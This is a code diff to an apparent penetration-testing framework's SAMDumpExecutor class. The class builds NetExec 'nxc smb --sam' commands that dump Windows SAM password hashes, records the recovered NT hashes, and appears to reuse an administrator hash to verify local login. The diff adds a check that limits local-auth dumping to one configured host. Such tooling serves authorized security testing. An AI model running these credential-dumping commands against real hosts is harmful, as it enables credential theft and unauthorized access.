@@ -31,6 +31,7 @@ class SAMDumpExecutor(ValidationExecutor):
     technique_class = "credential_access"
     terminal_kind = "secret_recovered"
     recovers_credentials = True
+    accepts_local_auth = True
     mutating = False
     verified_recipe = True  # an authorized lab member host: SAM read and local Administrator login
     pre = frozenset({states.S0_USER_CREDS})
@@ -53,6 +54,9 @@ class SAMDumpExecutor(ValidationExecutor):
                 "(verify local admin)"]
 
     def read_argv(self, ctx: ExecutorContext, host: str, *, dump: bool) -> list[str] | None:
+        local_host = ctx.config.local_auth_host
+        if local_host and local_host.casefold().rstrip(".") != host.casefold().rstrip("."):
+            return None
         auth = _auth_argv(ctx)
         if auth is None:
             return None
@@ -60,7 +64,7 @@ class SAMDumpExecutor(ValidationExecutor):
         host_id = (identity.get("netbios") or identity.get("host_id")
                    or host.split(".", 1)[0]).casefold()
         realm = ctx.config.domain.split(".", 1)[0].casefold()
-        if realm == host_id:
+        if local_host or realm == host_id:
             auth = ["--local-auth", *auth[2:]]
         return ["nxc", "smb", host, *auth, *(["--sam"] if dump else [])]
 
@@ -82,7 +86,10 @@ class SAMDumpExecutor(ValidationExecutor):
             gate.update(classifier="approved", op="sam_dump")
         argv = self.read_argv(ctx, host, dump=True)
         if argv is None:
-            artifact["errors"].append("missing_auth")
+            artifact["errors"].append(
+                "local_credential_host_mismatch" if ctx.config.local_auth_host
+                and ctx.config.local_auth_host.casefold().rstrip(".") != host.casefold().rstrip(".")
+                else "missing_auth")
             return artifact
         # NetExec writes SAM records and its credential database beneath NXC_PATH.
         # Keep both tool calls private to this invocation. The runner must stop
@@ -115,7 +122,8 @@ class SAMDumpExecutor(ValidationExecutor):
                        identity.get("netbios") or host.split(".", 1)[0])
         for account, (rid, nt_hash) in sorted(records.items()):
             artifact["_reveal"].append(SecretReveal(
-                self.technique, "nt_hash", f"{local_realm}\\{account}", nt_hash))
+                self.technique, "nt_hash", f"{local_realm}\\{account}", nt_hash,
+                auth_scope="local", auth_host=host))
         verified = False
         if admin and auth is not None:
             name, nt_hash = admin
